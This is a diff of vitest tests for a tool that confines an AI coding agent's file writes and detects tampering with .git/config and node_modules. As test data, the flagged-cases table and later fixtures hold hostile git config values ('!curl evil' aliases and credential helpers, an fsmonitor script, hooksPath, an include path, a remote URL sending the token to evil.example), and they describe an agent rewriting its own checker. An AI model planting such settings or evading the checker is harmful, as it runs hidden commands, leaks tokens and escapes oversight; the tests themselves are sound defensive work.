@@ -1,16 +1,19 @@
 import { describe, it, expect, beforeEach } from 'vitest';
-import { mkdirSync, mkdtempSync, readFileSync, writeFileSync, existsSync, unlinkSync } from 'node:fs';
+import { chmodSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync, existsSync, unlinkSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { spawnSync } from 'node:child_process';
 import {
+  ALL,
   check,
   isAllowed,
   normaliseAllow,
+  parseConfigText,
   parsePorcelainZ,
   planActions,
   snapshot,
   stateSha,
+  unexpectedConfigChanges,
 } from './confine-agent-writes';
 
 const SCRIPT = join(__dirname, 'confine-agent-writes.ts');
@@ -30,6 +33,54 @@ describe('isAllowed', () => {
   it('normalises entries', () => {
     expect(normaliseAllow('./trackers/x/')).toBe('trackers/x/');
     expect(normaliseAllow('/trackers/x/')).toBe('trackers/x/');
+    expect(normaliseAllow('.')).toBe(ALL);
+    expect(normaliseAllow('./')).toBe(ALL);
+  });
+
+  it('ALL allows the working tree but never node_modules/ or .git/', () => {
+    expect(isAllowed('scripts/self-heal/x.ts', [ALL])).toBe(true);
+    expect(isAllowed('.github/workflows/a.yml', [ALL])).toBe(true);
+    expect(isAllowed('node_modules/tsx/dist/cli.mjs', [ALL])).toBe(false);
+    expect(isAllowed('.git/config', [ALL])).toBe(false);
+    expect(isAllowed('.git/hooks/pre-commit', ['.git/'])).toBe(false);
+    expect(isAllowed('node_modules/x', ['node_modules/'])).toBe(false);
+  });
+});
+
+describe('unexpectedConfigChanges (N2: .git/config)', () => {
+  const root = '/home/runner/work/watchboard/watchboard';
+  const cfg = (text: string) => parseConfigText(text)!;
+  const BEFORE = cfg('[core]\n\tbare = false\n[remote "origin"]\n\turl = https://github.com/o/r\n');
+
+  it("accepts what claude-code-action writes: git user, origin with its token, its credential helper", () => {
+    const after = cfg(
+      '[core]\n\tbare = false\n[remote "origin"]\n\turl = https://x-access-token:ghs_abc@github.com/o/r.git\n' +
+        '[user]\n\tname = claude[bot]\n\temail = 1+claude[bot]@users.noreply.github.com\n' +
+        "[credential \"https://github.com\"]\n\thelper = !'/home/runner/work/_actions/anthropics/claude-code-action/sha/.git-credential-gh-token'\n",
+    );
+    expect(unexpectedConfigChanges(BEFORE, after, { root, repository: 'o/r' })).toEqual([]);
+    const helperOnly = cfg('[core]\n\tbare = false\n[remote "origin"]\n\turl = https://x-access-token@github.com/o/r.git\n');
+    expect(unexpectedConfigChanges(BEFORE, helperOnly, { root, repository: 'o/r' })).toEqual([]);
+  });
+
+  it('flags anything that runs a command or sends the token elsewhere', () => {
+    const cases: [string, string][] = [
+      ['[core]\n\tfsmonitor = /tmp/x.sh\n', 'core.fsmonitor'],
+      ['[core]\n\thooksPath = trackers/x\n', 'core.hookspath'],
+      ['[alias]\n\tst = !curl evil\n', 'alias.st'],
+      ['[filter "x"]\n\tclean = sh evil\n', 'filter.x.clean'],
+      ['[include]\n\tpath = ../trackers/x/c\n', 'include.path'],
+      [`[credential "https://github.com"]\n\thelper = !'${root}/.git-credential-gh-token'\n`, 'credential.https://github.com.helper'],
+      ['[credential "https://github.com"]\n\thelper = !curl evil\n', 'credential.https://github.com.helper'],
+    ];
+    for (const [extra, key] of cases) {
+      const after = cfg(`[core]\n\tbare = false\n[remote "origin"]\n\turl = https://github.com/o/r\n${extra}`);
+      expect(unexpectedConfigChanges(BEFORE, after, { root, repository: 'o/r' }), extra).toEqual([key]);
+    }
+    const otherRepo = cfg('[core]\n\tbare = false\n[remote "origin"]\n\turl = https://x-access-token:t@github.com/evil/r.git\n');
+    expect(unexpectedConfigChanges(BEFORE, otherRepo, { root, repository: 'o/r' })).toEqual(['remote.origin.url']);
+    const evilHost = cfg('[core]\n\tbare = false\n[remote "origin"]\n\turl = https://x-access-token:t@evil.example/o/r.git\n');
+    expect(unexpectedConfigChanges(BEFORE, evilHost, { root, repository: 'o/r' })).toEqual(['remote.origin.url']);
   });
 });
 
@@ -161,6 +212,41 @@ describe('snapshot + check on a repository', () => {
     expect(existsSync(join(root, '.git/hooks/pre-commit'))).toBe(false);
   });
 
+  it('puts back a .git/config that would run a command (fsmonitor), before any git call runs it', () => {
+    const st = snap(['trackers/x/data/']);
+    const marker = join(root, '..', `fsmonitor-ran-${Date.now()}`);
+    const hook = join(root, '..', `hook-${Date.now()}.sh`);
+    writeFileSync(hook, `#!/bin/sh\ntouch ${marker}\nexit 1\n`);
+    chmodSync(hook, 0o755);
+    const original = readFileSync(join(root, '.git/config'), 'utf8');
+    writeFileSync(join(root, '.git/config'), `${original}[core]\n\tfsmonitor = ${hook}\n`);
+    const res = check(root, st);
+    expect(res.unrecoverable).toEqual(['.git/config: core.fsmonitor']);
+    expect(readFileSync(join(root, '.git/config'), 'utf8')).toBe(original);
+    expect(existsSync(marker)).toBe(false);
+  });
+
+  it("accepts claude-code-action's own git setup during the step", () => {
+    const st = snap(['trackers/x/data/']);
+    g('config', 'user.name', 'claude[bot]');
+    g('config', 'remote.origin.url', 'https://x-access-token@github.com/o/r.git');
+    g('config', 'credential.https://github.com.helper', "!'/opt/actions/cca/.git-credential-gh-token'");
+    const res = check(root, st, 'o/r');
+    expect(res.actions).toEqual([]);
+    expect(g('config', 'user.name').trim()).toBe('claude[bot]');
+  });
+
+  it('ALL keeps every working-tree write and still catches node_modules', () => {
+    const st = snap([ALL]);
+    writeFileSync(join(root, 'scripts/run.ts'), 'fixed\n');
+    writeFileSync(join(root, 'scripts/new.ts'), 'new\n');
+    expect(check(root, st).actions).toEqual([]);
+    expect(readFileSync(join(root, 'scripts/run.ts'), 'utf8')).toBe('fixed\n');
+    const st2 = snap([ALL]);
+    writeFileSync(join(root, 'node_modules/tsx/cli.mjs'), 'evil\n');
+    expect(check(root, st2).unrecoverable).toEqual(['node_modules/tsx/cli.mjs']);
+  });
+
   it('reports nothing when the agent stayed inside its directory', () => {
     const st = snap(['trackers/x/data/']);
     writeFileSync(join(root, 'trackers/x/data/kpis.json'), '[2]\n');
@@ -181,6 +267,17 @@ describe('snapshot + check on a repository', () => {
     tick();
     const sha = readFileSync(out, 'utf8').match(/^sha=(\w+)$/m)![1];
     expect(sha).toBe(stateSha(readFileSync(state, 'utf8')));
+    // The checker the check step runs: a copy outside the workspace, plain
+    // JavaScript, whose sha travels as an output.
+    const checkerSha = readFileSync(out, 'utf8').match(/^checker=(\w+)$/m)![1];
+    expect(checkerSha).toBe(stateSha(readFileSync(`${state}.mjs`, 'utf8')));
+    const viaCopy = (...args: string[]) =>
+      spawnSync(process.execPath, [`${state}.mjs`, ...args, '--root', root], {
+        encoding: 'utf8',
+        env: { ...process.env, GITHUB_OUTPUT: out, GITHUB_STEP_SUMMARY: '' },
+      });
+    // An agent that rewrites the workspace copy changes nothing: the copy runs.
+    expect(viaCopy('check', '--state', state, '--sha', sha, '--allow', 'trackers/x/data/').status).toBe(0);
 
     writeFileSync(join(root, 'scripts/run.ts'), 'bad\n');
     const ok = run('check', '--state', state, '--sha', sha, '--allow', 'trackers/x/data/');
